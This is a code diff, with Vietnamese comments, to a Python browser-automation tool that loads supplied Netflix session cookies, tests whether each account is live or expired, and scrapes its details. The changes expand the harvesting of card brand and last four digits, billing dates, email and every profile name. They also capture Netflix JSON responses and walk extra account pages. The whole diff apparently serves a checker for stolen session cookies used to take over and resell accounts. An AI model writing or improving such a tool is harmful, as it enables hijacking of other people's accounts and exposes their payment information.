@@ -906,7 +906,7 @@ def _format_netflix_date(value):
         return ""
 
     # ISO YYYY-MM-DD
-    m = re.match(r'^(\d{4})-(\d{1,2})-(\d{1,2})', s)
+    m = re.search(r'(\d{4})-(\d{1,2})-(\d{1,2})', s)
     if m:
         try:
             dt = date(int(m.group(1)), int(m.group(2)), int(m.group(3)))
@@ -915,7 +915,7 @@ def _format_netflix_date(value):
             pass
 
     # Vietnamese: "18 tháng 11, 2022" or "18 tháng 11 năm 2022"
-    m = re.match(r'^(\d{1,2})\s+tháng\s+(\d{1,2})(?:,?\s*(?:năm\s+)?)(\d{4})', s, re.IGNORECASE)
+    m = re.search(r'(\d{1,2})\s+tháng\s+(\d{1,2})(?:,?\s*(?:năm\s+)?)(\d{4})', s, re.IGNORECASE)
     if m:
         try:
             dt = date(int(m.group(3)), int(m.group(2)), int(m.group(1)))
@@ -923,8 +923,8 @@ def _format_netflix_date(value):
         except ValueError:
             pass
 
-    # Day Month Year (e.g. "18 Nov 2022", "18 de noviembre de 2022", "18 December 2026")
-    m = re.match(r'^(\d{1,2})\s*(?:de\s+|th\s+)?([A-Za-zÀ-ÿ\.]+)\s*(?:de\s+|,?\s*)(\d{4})', s)
+    # Day Month Year (e.g. "18 Nov 2022", "18 de noviembre de 2022", "18 December 2026", "4 ene. 2027")
+    m = re.search(r'\b(\d{1,2})\s*(?:de\s+|th\s+)?([A-Za-zÀ-ÿ]+)\.?\s*(?:de\s+|,?\s*)(\d{4})\b', s)
     if m:
         mon = _MONTH_MAP.get(m.group(2).rstrip('.').lower())
         if mon:
@@ -935,7 +935,7 @@ def _format_netflix_date(value):
                 pass
 
     # Month Day, Year (e.g. "November 18, 2022", "Dec 18, 2026")
-    m = re.match(r'^([A-Za-zÀ-ÿ\.]+)\s+(\d{1,2}),?\s+(\d{4})', s)
+    m = re.search(r'\b([A-Za-zÀ-ÿ]+)\.?\s+(\d{1,2}),?\s+(\d{4})\b', s)
     if m:
         mon = _MONTH_MAP.get(m.group(1).rstrip('.').lower())
         if mon:
@@ -945,8 +945,25 @@ def _format_netflix_date(value):
             except ValueError:
                 pass
 
+    # Numeric DD/MM/YYYY or DD-MM-YYYY or DD.MM.YYYY
+    m = re.search(r'\b(\d{1,2})[/.\-](\d{1,2})[/.\-](\d{4})\b', s)
+    if m:
+        d1, d2, yr = int(m.group(1)), int(m.group(2)), int(m.group(3))
+        if 1 <= d2 <= 12 and 1 <= d1 <= 31:
+            try:
+                dt = date(yr, d2, d1)
+                return f"{dt.day} {dt.strftime('%b %Y')}"
+            except ValueError:
+                pass
+        elif 1 <= d1 <= 12 and 1 <= d2 <= 31:
+            try:
+                dt = date(yr, d1, d2)
+                return f"{dt.day} {dt.strftime('%b %Y')}"
+            except ValueError:
+                pass
+
     # Month Year only (e.g. "November 2022", "noviembre de 2022", "Tháng 11 năm 2022")
-    m = re.match(r'^tháng\s+(\d{1,2})\s*(?:năm\s+|,?\s*)(\d{4})', s, re.IGNORECASE)
+    m = re.search(r'tháng\s+(\d{1,2})\s*(?:năm\s+|,?\s*)(\d{4})', s, re.IGNORECASE)
     if m:
         try:
             dt = date(int(m.group(2)), int(m.group(1)), 1)
@@ -954,7 +971,7 @@ def _format_netflix_date(value):
         except ValueError:
             pass
 
-    m = re.match(r'^([A-Za-zÀ-ÿ\.]+)\s+(?:de\s+)?(\d{4})$', s)
+    m = re.search(r'\b([A-Za-zÀ-ÿ]+)\.?\s+(?:de\s+)?(\d{4})\b', s)
     if m:
         mon = _MONTH_MAP.get(m.group(1).rstrip('.').lower())
         if mon:
@@ -1069,18 +1086,25 @@ def _extract_payment_from_sources(json_objs, html_text, body_text, dom_hints):
         if not isinstance(entry, dict):
             return
         brand = ""
-        for k in ("mopType", "cardType", "brand", "paymentType", "paymentOptionType", "type", "name", "displayName"):
+        for k in (
+            "mopType", "cardType", "brand", "brandName", "mopLogo", "mopName",
+            "paymentMethodType", "paymentType", "paymentOptionType",
+            "partnerDisplayName", "billingPartner", "type", "name", "displayName",
+        ):
             v = entry.get(k)
-            if isinstance(v, dict) and "value" in v:
-                v = v["value"]
+            if isinstance(v, dict):
+                v = v.get("value") or v.get("name") or v.get("type") or v.get("label")
             if isinstance(v, str) and v.strip():
                 brand = v.strip()
                 break
         digits = ""
-        for k in ("lastFour", "last4", "displayText", "maskedAccountNumber", "accountNumber", "cardNumber", "summary"):
+        for k in (
+            "lastFour", "last4", "accountNumberLastFour", "displayText",
+            "maskedAccountNumber", "accountNumber", "cardNumber", "summary", "label",
+        ):
             v = entry.get(k)
-            if isinstance(v, dict) and "value" in v:
-                v = v["value"]
+            if isinstance(v, dict):
+                v = v.get("value") or v.get("text") or v.get("formatted")
             if isinstance(v, str) and re.search(r'\d{4}', v):
                 digits = v.strip()
                 break
@@ -1103,23 +1127,46 @@ def _extract_payment_from_sources(json_objs, html_text, body_text, dom_hints):
             cards.append((brand, digits))
         elif norm_key in _NON_CARD_PAYMENT_LABELS or norm_key.replace(' ', '_') in _NON_CARD_PAYMENT_LABELS:
             other_methods.append((brand, digits))
+        elif entry.get("partnerDisplayName") or entry.get("billingPartner"):
+            other_methods.append((brand, digits))
 
     for obj in json_objs:
         for d in _iter_nested_dicts(obj):
-            for list_key in ("paymentMethods", "mops", "billingMethods", "paymentOptions"):
+            for list_key in ("paymentMethods", "mops", "billingMethods", "paymentOptions", "paymentMethodSummaries"):
                 if isinstance(d.get(list_key), list):
                     for item in d[list_key]:
                         collect_method(item)
-            for single_key in ("paymentMethod", "currentPaymentMethod", "primaryPaymentMethod", "mop"):
+            for single_key in ("paymentMethod", "currentPaymentMethod", "primaryPaymentMethod", "mop", "paymentOption"):
                 if isinstance(d.get(single_key), dict):
                     collect_method(d[single_key])
-            if any(k in d for k in ("mopType", "cardType", "lastFour", "last4")):
+            if any(k in d for k in ("mopType", "cardType", "mopLogo", "lastFour", "last4", "accountNumberLastFour", "partnerDisplayName")):
                 collect_method(d)
 
     if cards:
         return _format_payment_entry(cards[0][0], cards[0][1], cc_count=len(cards))
     if other_methods:
         return _format_payment_entry(other_methods[0][0], other_methods[0][1], cc_count=0)
+
+    # Raw HTML JSON fallback
+    if html_text:
+        html_cards = []
+        for m in re.finditer(
+            r'"(?:mopType|cardType|mopLogo|brandName)"\s*:\s*"(VISA|MASTERCARD|MASTER\s*CARD|AMEX|AMERICAN\s*EXPRESS|DISCOVER|JCB|DINERS|PAYPAL|GIFT_CARD|DIRECT_DEBIT)"',
+            html_text,
+            re.IGNORECASE,
+        ):
+            brand = m.group(1)
+            window = html_text[max(0, m.start() - 200):m.end() + 400]
+            dm = re.search(r'"(?:lastFour|last4|displayText|maskedAccountNumber|accountNumberLastFour)"\s*:\s*"[^"]*?(\d{4})"', window)
+            last4 = dm.group(1) if dm else ""
+            norm_b = re.sub(r'[\s\-_]+', ' ', brand.upper())
+            if norm_b in _CARD_BRAND_LABELS:
+                if (norm_b, last4) not in html_cards:
+                    html_cards.append((norm_b, last4))
+            elif norm_b in _NON_CARD_PAYMENT_LABELS or norm_b.replace(' ', '_') in _NON_CARD_PAYMENT_LABELS:
+                return _format_payment_entry(brand, last4, cc_count=0)
+        if html_cards:
+            return _format_payment_entry(html_cards[0][0], html_cards[0][1], cc_count=len(html_cards))
 
     # Fallback: DOM payment hints or visible body text
     search_texts = []
@@ -1133,9 +1180,10 @@ def _extract_payment_from_sources(json_objs, html_text, body_text, dom_hints):
         search_texts.append(body_text)
     combined = "\n".join(search_texts)
 
+    # Allow newlines and spaced dots like "• • • • 2102" or "•••• •••• •••• 2102"
     card_pattern = re.compile(
         r'\b(VISA|MASTERCARD|MASTER\s*CARD|AMEX|AMERICAN\s*EXPRESS|DISCOVER|JCB|DINERS)\b'
-        r'[^\n]{0,45}?(?:[•*xX·\.\-]{2,}\s*|\bending\s+in\s+|\bterminada\s+en\s+|\bđuôi\s+)(\d{4})\b',
+        r'[\s\S]{0,60}?(?:(?:[•*xX·\.\-]\s*){2,}|\bending\s+in\s+|\bterminada\s+en\s+|\bđuôi\s+)(\d{4})\b',
         re.IGNORECASE,
     )
     matches = card_pattern.findall(combined)
@@ -1143,20 +1191,32 @@ def _extract_payment_from_sources(json_objs, html_text, body_text, dom_hints):
         unique_cards = list(dict.fromkeys((m[0].upper(), m[1]) for m in matches))
         return _format_payment_entry(unique_cards[0][0], unique_cards[0][1], cc_count=len(unique_cards))
 
-    # Card brand via img alt + masked digits anywhere near payment
+    # Card brand via img alt/src/aria-label + masked digits anywhere in payment/body
     if isinstance(dom_hints, dict) and dom_hints.get("payment_brands"):
-        digits_m = re.search(r'[•*·]{3,}\s*(\d{4})\b', combined)
+        digits_m = re.search(r'(?:(?:[•*·xX]\s*){3,}|\bending\s+in\s+|\bterminada\s+en\s+)(\d{4})\b', combined, re.IGNORECASE)
+        unique_brands = []
         for raw_b in dom_hints["payment_brands"]:
             norm_b = re.sub(r'[\s\-_]+', ' ', str(raw_b).strip().upper())
-            if norm_b in _CARD_BRAND_LABELS:
-                return _format_payment_entry(norm_b, digits_m.group(1) if digits_m else "", cc_count=1)
+            if norm_b not in unique_brands:
+                unique_brands.append(norm_b)
+        card_brands = [b for b in unique_brands if b in _CARD_BRAND_LABELS]
+        if card_brands:
+            return _format_payment_entry(card_brands[0], digits_m.group(1) if digits_m else "", cc_count=len(card_brands))
+        for norm_b in unique_brands:
             if norm_b in _NON_CARD_PAYMENT_LABELS or norm_b.replace(' ', '_') in _NON_CARD_PAYMENT_LABELS:
                 return _format_payment_entry(norm_b, digits_m.group(1) if digits_m else "", cc_count=0)
 
-    # Non-card payment text fallback (PayPal, Gift Card, Apple, Google Play)
-    non_card_m = re.search(r'\b(PayPal|Gift\s*Card|Direct\s*Debit|Apple\s*Billing|Google\s*Play|iDEAL)\b', combined, re.IGNORECASE)
+    # Non-card / carrier / partner payment text fallback
+    non_card_m = re.search(
+        r'\b(PayPal|Gift\s*Card|Direct\s*Debit|SEPA|Apple\s*(?:Billing|Pay)|Google\s*Play|iDEAL|'
+        r'Movistar|Vodafone|Orange|Yoigo|Telefónica|Telefonica|O2|Sky|Virgin\s*Media|T-Mobile|Verizon)\b',
+        combined,
+        re.IGNORECASE,
+    )
     if non_card_m:
-        return _format_payment_entry(non_card_m.group(1), "", cc_count=0)
+        found = non_card_m.group(1).strip()
+        formatted = _format_payment_entry(found, "", cc_count=0)
+        return formatted or found
 
     return ""
 
@@ -1197,7 +1257,7 @@ def _extract_profiles_from_sources(json_objs, html_text, dom_hints):
                             add_profile(val.get("profileName") or val.get("name"))
                         add_profile(item.get("profileName") or item.get("name"))
 
-    if not profiles and html_text:
+    if html_text:
         for m in re.finditer(r'"profileName"\s*:\s*"([^"\\]{1,60}(?:\\.[^"\\]{0,20})*)"', html_text):
             add_profile(m.group(1))
 
@@ -1208,8 +1268,8 @@ def _extract_profiles_from_sources(json_objs, html_text, dom_hints):
     return profiles
 
 
-def extract_netflix_account_info(html="", body_text="", runtime_json=None, dom_hints=None, status_code="LIVE"):
-    """Trích xuất thông tin chi tiết tài khoản Netflix từ runtime JSON, HTML và nội dung trang."""
+def extract_netflix_account_info(html="", body_text="", runtime_json=None, dom_hints=None, status_code="LIVE", extra_jsons=None):
+    """Trích xuất thông tin chi tiết tài khoản Netflix từ runtime JSON, XHR JSON, HTML và nội dung trang."""
     status_map = {
         "LIVE": "Active",
         "EXPIRED": "Expired / On Hold",
@@ -1237,6 +1297,10 @@ def extract_netflix_account_info(html="", body_text="", runtime_json=None, dom_h
                 json_objs.append(parsed_rt)
         except Exception:
             pass
+    if isinstance(extra_jsons, list):
+        for item in extra_jsons:
+            if isinstance(item, (dict, list)):
+                json_objs.append(item)
 
     decoded_html = _decode_netflix_escapes(html or "")
 
@@ -1292,16 +1356,25 @@ def extract_netflix_account_info(html="", body_text="", runtime_json=None, dom_h
     info["payment"] = _extract_payment_from_sources(json_objs, decoded_html, body_text or "", dom_hints)
 
     # Next Billing
-    nb_val = _extract_first_scalar(json_objs, ("nextBillingDate", "formattedNextBillingDate", "nextPaymentDate", "nextChargeDate"))
+    nb_val = _extract_first_scalar(
+        json_objs,
+        ("nextBillingDate", "formattedNextBillingDate", "nextPaymentDate", "nextChargeDate", "billingDate", "nextInvoiceDate"),
+    )
     if not nb_val and decoded_html:
-        m = re.search(r'"(?:nextBillingDate|formattedNextBillingDate|nextPaymentDate|nextChargeDate)"\s*:\s*"([^"]{3,50})"', decoded_html)
+        m = re.search(
+            r'"(?:nextBillingDate|formattedNextBillingDate|nextPaymentDate|nextChargeDate|billingDate)"\s*:\s*(?:"([^"]{3,60})"|\{\s*"[^"]+"\s*:\s*"([^"]{3,60})")',
+            decoded_html,
+        )
         if m:
-            nb_val = m.group(1)
+            nb_val = m.group(1) or m.group(2)
+    if not nb_val and isinstance(dom_hints, dict) and dom_hints.get("next_billing_text"):
+        nb_val = dom_hints["next_billing_text"]
     if not nb_val and body_text:
         m = re.search(
-            r'(?:next\s+(?:billing\s+date|payment(?:\s+date)?)|ngày\s+thanh\s+toán\s+tiếp\s+theo|'
-            r'khoản\s+thanh\s+toán\s+tiếp\s+theo|próximo\s+pago|próxima\s+fecha\s+de\s+facturación|'
-            r'prochaine\s+date\s+de\s+facturation|nächster\s+abrechnungstermin)\s*[:\-]?\s*([^\n|]{4,40})',
+            r'(?:your\s+next\s+billing\s+date\s+is|next\s+(?:billing\s+date|payment(?:\s+date)?)|'
+            r'ngày\s+thanh\s+toán\s+tiếp\s+theo|khoản\s+thanh\s+toán\s+tiếp\s+theo|'
+            r'tu\s+próxima\s+fecha\s+de\s+facturación\s+es|próxima\s+fecha\s+de\s+facturación|próximo\s+pago|'
+            r'prochaine\s+date\s+de\s+facturation|nächster\s+abrechnungstermin)\s*[:\-]?\s*[\r\n]*\s*([^\r\n|]{4,60})',
             body_text,
             re.IGNORECASE,
         )
@@ -1346,8 +1419,15 @@ def merge_account_info(base, extra):
     for key in ("status", "region", "member_since", "plan", "payment", "next_billing", "email"):
         if not merged.get(key) and extra.get(key):
             merged[key] = extra[key]
-    if not merged.get("profiles") and extra.get("profiles"):
-        merged["profiles"] = list(extra["profiles"])
+    combined_profiles = []
+    seen_profiles = set()
+    for src in (merged.get("profiles") or [], extra.get("profiles") or []):
+        for p in src:
+            name = str(p or "").strip()
+            if name and name.lower() not in seen_profiles and name.lower() not in _IGNORED_PROFILE_NAMES:
+                seen_profiles.add(name.lower())
+                combined_profiles.append(name)
+    merged["profiles"] = combined_profiles
     return merged
 
 
@@ -1393,7 +1473,10 @@ def _read_page_snapshot(page):
         pass
     try:
         evaluated = page.evaluate("""() => {
-            const out = { runtime: null, dom: { profiles: [], payment_brands: [], payment_text: '', plan_text: '', email: '' } };
+            const out = {
+                runtime: null,
+                dom: { profiles: [], payment_brands: [], payment_text: '', next_billing_text: '', plan_text: '', email: '' }
+            };
             try {
                 if (window.netflix) {
                     out.runtime = {
@@ -1404,7 +1487,10 @@ def _read_page_snapshot(page):
             } catch (e) {}
             try {
                 const profileEls = document.querySelectorAll(
-                    '[data-uia="profile-name"], [data-uia="account-profile-name"], .profile-name, li.single-profile h3, [data-uia*="profile-list"] button span'
+                    '.profile-name, li.profile .profile-name, a.profile-link .profile-name, ' +
+                    '[data-uia="profile-name"], [data-uia="account-profile-name"], ' +
+                    'li.single-profile h3, [data-uia*="profile-list"] button span, ' +
+                    'ul.choose-profile li a span'
                 );
                 profileEls.forEach(el => {
                     const t = (el.textContent || '').trim();
@@ -1414,13 +1500,27 @@ def _read_page_snapshot(page):
                 if (emailEl) out.dom.email = (emailEl.textContent || '').trim();
                 const planEl = document.querySelector('[data-uia*="plan-label"], [data-uia*="plan-name"], [data-uia*="membership-plan"]');
                 if (planEl) out.dom.plan_text = (planEl.textContent || '').trim();
-                const payEl = document.querySelector('[data-uia*="payment"], [data-uia*="mop"]');
-                if (payEl) out.dom.payment_text = (payEl.textContent || '').trim();
-                document.querySelectorAll('img[alt]').forEach(img => {
-                    const alt = (img.getAttribute('alt') || '').trim();
-                    if (/^(visa|mastercard|master card|amex|american express|discover|jcb|diners|paypal)$/i.test(alt)) {
-                        out.dom.payment_brands.push(alt);
-                    }
+                const payTexts = [];
+                document.querySelectorAll('[data-uia*="payment"], [data-uia*="mop"], [data-uia*="billing"], [data-uia*="card"]').forEach(el => {
+                    const t = (el.textContent || '').trim();
+                    if (t && t.length <= 200) payTexts.push(t);
+                });
+                out.dom.payment_text = payTexts.join('\\n');
+                const nbEl = document.querySelector('[data-uia*="next-billing"], [data-uia*="next-payment"], [data-uia*="billing-date"]');
+                if (nbEl) out.dom.next_billing_text = (nbEl.textContent || '').trim();
+                const brandRe = /(visa|mastercard|master[\\s_-]?card|amex|american[\\s_-]?express|discover|jcb|diners|paypal)/i;
+                document.querySelectorAll('img, svg, [aria-label], [data-uia*="mop"], [data-uia*="payment"]').forEach(el => {
+                    const attrs = [
+                        el.getAttribute && el.getAttribute('alt'),
+                        el.getAttribute && el.getAttribute('aria-label'),
+                        el.getAttribute && el.getAttribute('src'),
+                        el.getAttribute && el.getAttribute('data-uia'),
+                    ];
+                    attrs.forEach(val => {
+                        if (!val) return;
+                        const m = String(val).match(brandRe);
+                        if (m) out.dom.payment_brands.push(m[1].replace(/[_-]+/g, ' '));
+                    });
                 });
             } catch (e) {}
             return out;
@@ -1434,7 +1534,8 @@ def _read_page_snapshot(page):
     return html, raw_body, runtime_json, dom_hints
 
 
-def _collect_netflix_account_info(page, status_code):
+def _collect_netflix_account_info(page, status_code, captured_jsons=None):
+    captured_jsons = captured_jsons if isinstance(captured_jsons, list) else []
     html, raw_body, runtime_json, dom_hints = _read_page_snapshot(page)
     info = extract_netflix_account_info(
         html=html,
@@ -1442,24 +1543,23 @@ def _collect_netflix_account_info(page, status_code):
         runtime_json=runtime_json,
         dom_hints=dom_hints,
         status_code=status_code,
+        extra_jsons=captured_jsons,
     )
 
-    # Nếu đang có HTML thật (không phải mock) và trang /account mới ẩn bớt mục sang trang con, đọc thêm nhanh
+    # Nếu đang có HTML thật (không phải mock), kiểm tra thêm trang con để lấy đủ Profiles, Payment, Next Billing, Email
     if not (isinstance(html, str) and len(html) > 100):
         return info
 
-    subpages = []
-    if not all(info.get(k) for k in ("plan", "payment", "next_billing", "member_since")):
-        subpages.append("https://www.netflix.com/account/membership")
-    if not info.get("profiles"):
-        subpages.append("https://www.netflix.com/account/profiles")
-    if not info.get("email"):
-        subpages.append("https://www.netflix.com/account/security")
-
-    for url in subpages:
+    def visit_and_merge(url, wait_selector=None):
+        nonlocal info
         try:
             resp = page.goto(url, wait_until="domcontentloaded", timeout=15000)
-            time.sleep(1.5)
+            if wait_selector:
+                try:
+                    page.wait_for_selector(wait_selector, timeout=5000)
+                except Exception:
+                    pass
+            time.sleep(2.0)
             if resp and resp.ok and "login" not in (page.url or "").lower():
                 sub_html, sub_body, sub_rt, sub_dom = _read_page_snapshot(page)
                 extra = extract_netflix_account_info(
@@ -1468,10 +1568,35 @@ def _collect_netflix_account_info(page, status_code):
                     runtime_json=sub_rt,
                     dom_hints=sub_dom,
                     status_code=status_code,
+                    extra_jsons=captured_jsons,
                 )
                 info = merge_account_info(info, extra)
         except Exception:
-            continue
+            pass
+
+    if not all(info.get(k) for k in ("plan", "payment", "next_billing", "member_since")):
+        visit_and_merge(
+            "https://www.netflix.com/account/membership",
+            wait_selector='[data-uia*="payment"], [data-uia*="next-billing"], [data-uia*="plan"]',
+        )
+
+    # Trang /YourAccount thường chỉ có 1 profile đang chọn -> luôn mở /profiles/manage để lấy đủ toàn bộ hồ sơ
+    if len(info.get("profiles") or []) <= 1:
+        visit_and_merge(
+            "https://www.netflix.com/profiles/manage",
+            wait_selector='.profile-name, [data-uia="profile-name"]',
+        )
+    if len(info.get("profiles") or []) <= 1:
+        visit_and_merge(
+            "https://www.netflix.com/account/profiles",
+            wait_selector='[data-uia="account-profile-name"], [data-uia*="profile"]',
+        )
+
+    if not info.get("email"):
+        visit_and_merge(
+            "https://www.netflix.com/account/security",
+            wait_selector='[data-uia="account-email"], [data-uia*="email"]',
+        )
 
     return info
 
@@ -1495,6 +1620,31 @@ def check_netflix_cookie_live(cookie_text):
                 )
                 context.add_cookies(cookies)
                 page = context.new_page()
+
+                captured_jsons = []
+
+                def _capture_json_response(resp):
+                    try:
+                        url = (resp.url or "").lower()
+                        if "netflix.com" not in url:
+                            return
+                        if not any(k in url for k in ("graphql", "pathevaluator", "account", "member", "profile", "shakti")):
+                            return
+                        ctype = (resp.headers.get("content-type") or "").lower()
+                        if "json" not in ctype:
+                            return
+                        if len(captured_jsons) >= 25:
+                            return
+                        data = resp.json()
+                        if isinstance(data, (dict, list)):
+                            captured_jsons.append(data)
+                    except Exception:
+                        pass
+
+                try:
+                    page.on("response", _capture_json_response)
+                except Exception:
+                    pass
 
                 stage = 'page'
                 response = page.goto("https://www.netflix.com/YourAccount",
@@ -1525,7 +1675,7 @@ def check_netflix_cookie_live(cookie_text):
                 )
                 if any(signal in body for signal in inactive_signals):
                     try:
-                        _last_check_details.info = _collect_netflix_account_info(page, 'EXPIRED')
+                        _last_check_details.info = _collect_netflix_account_info(page, 'EXPIRED', captured_jsons)
                     except Exception:
                         _last_check_details.info = None
                     return 'EXPIRED', "Netflix báo gói đã hết hạn, tạm ngưng hoặc có lỗi thanh toán."
@@ -1540,7 +1690,7 @@ def check_netflix_cookie_live(cookie_text):
                                               'a[href*="/changeplan" i]').all()
                     if any(signal in body for signal in active_signals) or any(link.is_visible() for link in plan_links):
                         try:
-                            _last_check_details.info = _collect_netflix_account_info(page, 'LIVE')
+                            _last_check_details.info = _collect_netflix_account_info(page, 'LIVE', captured_jsons)
                         except Exception:
                             _last_check_details.info = None
                         return 'LIVE', "Cookie hoạt động và gói cước còn hiệu lực."
